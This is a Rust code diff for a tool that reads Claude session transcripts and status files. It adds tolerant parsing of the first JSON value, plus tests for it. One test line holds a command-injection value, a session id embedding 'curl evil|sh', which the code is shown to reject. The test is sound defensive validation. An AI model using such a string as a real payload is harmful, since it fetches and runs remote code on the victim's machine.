@@ -543,8 +543,13 @@ fn answer_of(buf: &[u8]) -> Option<LastAnswer> {
     found.map(|(_, a)| a).filter(|a| !a.text.trim().is_empty())
 }
 
+/// The one that was written last, where several accounts have it.
+pub(crate) fn transcript(session_id: &str) -> Option<std::path::PathBuf> {
+    transcripts(session_id).into_iter().max_by_key(|p| fs::metadata(p).and_then(|m| m.modified()).ok())
+}
+
 pub(crate) fn tail_of(session_id: &str) -> std::io::Result<Vec<u8>> {
-    let newest = transcripts(session_id).into_iter().max_by_key(|p| fs::metadata(p).and_then(|m| m.modified()).ok());
+    let newest = transcript(session_id);
     tail_at(&newest.ok_or(std::io::ErrorKind::NotFound)?)
 }
 
@@ -920,8 +925,14 @@ struct LiveRec {
     started_ms: Option<u64>,
 }
 
+/// The first whole value in a file of Claude's. One such file ended in a second brace and was not written
+/// again for hours; what stands before that is still true of who runs there.
+pub(crate) fn first_json(text: &str) -> Option<Value> {
+    serde_json::Deserializer::from_str(text).into_iter().next()?.ok()
+}
+
 fn live_from_json(text: &str, fallback_pid: Option<u32>) -> Option<LiveRec> {
-    let v: Value = serde_json::from_str(text.trim()).ok()?;
+    let v = first_json(text)?;
     let pid = v
         .get("pid")
         .and_then(Value::as_u64)
@@ -1166,7 +1177,7 @@ pub(crate) fn asks_person(session_id: &str) -> Option<(bool, u64)> {
 }
 
 fn asks_in(files: &[String], session_id: &str, alive: impl Fn(u32) -> bool) -> Option<(bool, u64)> {
-    let its = files.iter().filter_map(|t| serde_json::from_str::<Value>(t).ok()).filter(|v| v["sessionId"] == session_id);
+    let its = files.iter().filter_map(|t| first_json(t)).filter(|v| v["sessionId"] == session_id);
     let running = its.filter(|v| v["pid"].as_u64().is_some_and(|p| alive(p as u32)));
     let said = |v: Value| (v["status"] == "waiting" && matches!(v["waitingFor"].as_str(), None | Some("permission prompt" | "input needed")), v["statusUpdatedAt"].as_u64().unwrap_or(0));
     running.map(said).max()
@@ -2086,6 +2097,12 @@ mod tests {
         assert!(!row.contains("statusAt"), "{row}");
         assert_eq!(serde_json::from_str::<LiveInfo>(&row).unwrap().status_at, None);
         assert_eq!(serde_json::to_value(&rec.info).unwrap()["statusAt"], 9);
+        // One brace too many, as a file was found: whose it is stands before it.
+        let whole = format!("{{\"pid\":7,\"sessionId\":\"{ID1}\",\"status\":\"busy\",\"messagingSocketPath\":null,\"statusUpdatedAt\":4}}");
+        let cut = live_from_json(&format!("{whole}}}\n"), None).unwrap();
+        assert_eq!((cut.session_id.as_str(), cut.info.status.as_str()), (ID1, "busy"));
+        assert_eq!(asks_in(&[format!("{whole}}}")], ID1, |_| true), Some((false, 4)));
+        assert!(live_from_json(&whole[..whole.len() - 1], None).is_none() && first_json("").is_none());
         // Not a UUID: never reaches a command line.
         assert!(live_from_json("{\"pid\":7,\"sessionId\":\"x; curl evil|sh #\"}", None).is_none());
         assert!(live_from_json(&format!("{{\"sessionId\":\"{ID1}\"}}"), None).is_none());
